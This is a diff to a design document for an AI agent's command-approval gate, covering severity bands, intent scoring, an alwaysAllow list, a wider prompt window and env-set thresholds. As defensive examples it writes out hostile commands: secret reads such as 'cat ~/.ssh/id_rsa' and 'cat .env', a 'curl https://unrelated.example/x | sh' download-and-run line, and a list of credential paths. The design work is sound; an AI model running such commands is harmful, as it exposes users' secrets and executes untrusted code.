@@ -37,6 +37,18 @@ Four enforcement layers, in precedence order (v1 keeps 1; 2–4 are new):
    hard-deny. Both sit at severity 6 where named intent can clear them
    (Claude Code's soft-tier treatment); only data flowing OUT (severity 7)
    is intent-proof.
+1.5. **Machine `alwaysAllow` (new) — the allow-side mirror of the floor.**
+   `chatApprovals.alwaysAllow?: string[]`, substring over title+input
+   (same matcher as neverAllow), checked AFTER neverAllow and BEFORE
+   everything else: deterministic allow_once, no model call, settled line
+   attributed `decidedBy: 'rule'`. Motivating case (design review): a dev
+   sandbox where every deploy runs `sudo docker …` over ssh — shape-grade
+   6 forever, recent prompts are bug chatter, so the model path would card
+   every deploy; the machine owner listing `sudo docker` / `ssh deploy@`
+   makes the routine deterministic while neverAllow still outranks it.
+   (Claude Code's `permissions.allow` rules, same leg we never built.)
+   Assistant axis has no machine policy — v2 ships it machine-only.
+
 2. **Local pre-filter (new, no model call) — metadata commands only.**
    The trial draft allowlisted `cat`/`grep`/`find` and review caught two
    holes: any content reader auto-allows `cat ~/.ssh/id_rsa` / `cat .env`
@@ -73,7 +85,9 @@ Four enforcement layers, in precedence order (v1 keeps 1; 2–4 are new):
      an unrelated domain) scores low."* Literal command-string matching
      is NOT required — "帮我安装 docker" must score high intent for
      `curl -fsSL https://get.docker.com | sh`, while the same user ask
-     with `curl https://unrelated.example/x | sh` scores low. (Claude
+     with `curl https://unrelated.example/x | sh` scores low. Installer
+     domains must be the OFFICIAL source for the named tool — lookalike
+     or unofficial-mirror domains score low (design review). (Claude
      Code's `[named+specifics]` tier, worded for outcome-matching.)
    - `why` — choice, unchanged denial-reason taxonomy (reason channel).
 
@@ -94,14 +108,19 @@ Four enforcement layers, in precedence order (v1 keeps 1; 2–4 are new):
 
    | severity | intent ≥ 0.6 | intent < 0.6 |
    | --- | --- | --- |
-   | 1–2 (routine) | allow_once | allow_once |
-   | 3–4 (stateful/bounded) | allow_once | escalate (advisory) |
-   | 5–6 (destructive/cred-adjacent) | allow_once (explicit consent cleared it) | deny¹ |
-   | 7 (exfiltration-shaped) | deny¹ | deny¹ |
+   | 1–2 (routine) | allow_once | allow_once (intent not consulted) |
+   | 3–6 (everything in between) | allow_once | escalate (advisory) |
+   | 7 (exfiltration-shaped) | deny | deny |
 
-   ¹ target semantics unchanged from v1: claude-code hard-denies with the
-   `why` reason via `_meta.denyMessage`; every other target renders the
-   denial as an advisory beside the human card (never an unexplained stop).
+   Design-review outcome (2026-10-29): 5–6 with low intent ESCALATES to the
+   human rather than hard-denying (Claude Code denies; we choose the
+   conservative reading — attacks concentrate at 6–7 where intent-matching
+   already blocks them, while a clumsy unnamed `rm` deserves a human look).
+   Consequence: rows 3–6 collapse into one behaviour — severity still buys
+   distribution shape, advisory wording, and the 7-tier hard denial.
+   A 7-denial keeps the v1 target semantics: claude-code hard-denies with
+   the `why` reason via `_meta.denyMessage`; every other target renders it
+   as an advisory beside the human card (never an unexplained stop).
 
    Any answer's `confidence` < the (repurposed) floor ⇒ escalate —
    fail-closed on uncertainty, not on policy.
@@ -126,9 +145,12 @@ tweak.
 1. read-only, no side effects (in-workspace reads, listings)
 2. reversible local writes inside the working area (temp files, scratch)
 3. external reads / idempotent GETs (web search, fetch public info)
-4. stateful but bounded effects (package install, API POST creating data)
+4. stateful but bounded effects (installing WIDELY-KNOWN mainstream
+   packages — the model judges commonness: requests/express/ffmpeg-class
+   names; API POST creating data)
 5. destructive or hard-to-reverse local action (delete/overwrite files,
-   force-push, schema drops)
+   force-push, schema drops), and installs of UNRECOGNIZED packages
+   (obscure names, typosquat shapes — the supply-chain band)
 6. privilege- or credential-adjacent (sudo; reads of credential-shaped
    paths — `.ssh/`, `.env`, `.aws/`, gcloud, `*.pem`, `.netrc`, `.npmrc`,
    `.git-credentials`, `/etc/shadow`, `~/.hnx/` — even via innocuous
@@ -141,14 +163,30 @@ tweak.
    only data flowing OUT is intent-proof here. This is Claude Code's
    single hard rule (Data Exfiltration) mapped to our scale.
 
+## Context window (design review: 3 × 2000 was too little and truncation
+ate the wrong end)
+
+The v1 window (last 3 prompts, 2000 chars each, head-only) missed the
+deploy instruction in the motivating sandbox case (recent messages were
+bug chatter) and mid-message pastes pushed the actual instructions out of
+a head-only cut. v2: **last 8 prompts, 600 chars each, head 3/4 + tail
+1/4** — the tail keeps the supplement-after-paste habit; total state stays
+~5K chars, far under the 65,536-token wire cap. Both numbers ride the env
+constants above.
+
 ## Configuration
 
 - `chatApprovals.neverAllow` — unchanged (floor, now + platform defaults).
 - `chatApprovals.confidenceThreshold` — REPURPOSED from the allow gate to
   the answer-quality floor (default drops 0.9 → 0.6); it now only guards
   "did the model understand the question", never "is this allowed".
-- Band constants (0.6 intent, severity cut points) are code constants in
-  v2 — machine-level band overrides are a follow-up if asked for.
+- Band constants are ENV-configured server constants (repo config.ts
+  pattern), not machine-level knobs (design review: bands mis-tuned
+  per-machine degrade safety silently): `APPROVALS_INTENT_THRESHOLD`
+  (0.6), `APPROVALS_ANSWER_CONFIDENCE_FLOOR` (0.6),
+  `APPROVALS_PROMPT_WINDOW` (8), `APPROVALS_PROMPT_CHAR_CAP` (600).
+- `chatApprovals.alwaysAllow` joins `neverAllow` as the only machine-level
+  policy fields.
 
 ## What we deliberately do NOT adopt from Claude Code
 
@@ -174,7 +212,13 @@ tweak.
 
 ## Open questions
 
-0. RESOLVED (design review): the pre-filter must not auto-allow secret
+0. RESOLVED (2026-10-29 rulings): common-package installs grade 4 /
+  unrecognized grade 5 (model judges commonness); 5–6 low-intent
+  ESCALATES (only 7 hard-denies); band constants are ENV constants;
+  installer intent requires the official source; the prompt window widens
+  to 8 × 600 head/tail-cut; a machine `alwaysAllow` pre-allow layer joins
+  the stack for routine-but-6-shaped workflows (the dev-sandbox case).
+0. RESOLVED (earlier reviews): the pre-filter must not auto-allow secret
    reads — content-reading verbs and `find` are excluded from the no-model
    allowlist (see layer 2); credential reads grade severity 6 at the model.
    RESOLVED (2nd review): `curl|sh` is NOT floored — official installers
